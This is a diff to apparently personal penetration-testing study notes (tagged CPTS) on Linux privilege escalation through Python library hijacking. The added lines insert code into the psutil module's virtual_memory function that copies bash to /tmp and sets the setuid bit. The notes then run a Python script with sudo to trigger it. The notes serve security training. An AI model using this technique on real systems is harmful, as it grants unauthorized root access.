@@ -1,4 +1,4 @@
-```markdown
+`
 ---
 tags:
   - cpts
@@ -64,9 +64,16 @@ sudo -l | grep SETENV | grep python
 ```bash
 # Find writable module location
 grep -r "def virtual_memory" /usr/local/lib/python3.8/dist-packages/psutil/*
-
+#example of maliscious code
+   def virtual_memory():
+       import os
+       os.system('cp /bin/bash /tmp/rootbash && chmod +s /tmp/rootbash')
+       # ... rest of original code ...
+       
 # Inject malicious code into the module
 vim /usr/local/lib/python3.8/dist-packages/psutil/__init__.py
+#the binary too launch wit sudo priv
+sudo  /usr/bin/python3 ./mem_status.py
 ```
 
 ### Attack Vector 2: Path Precedence Exploitation
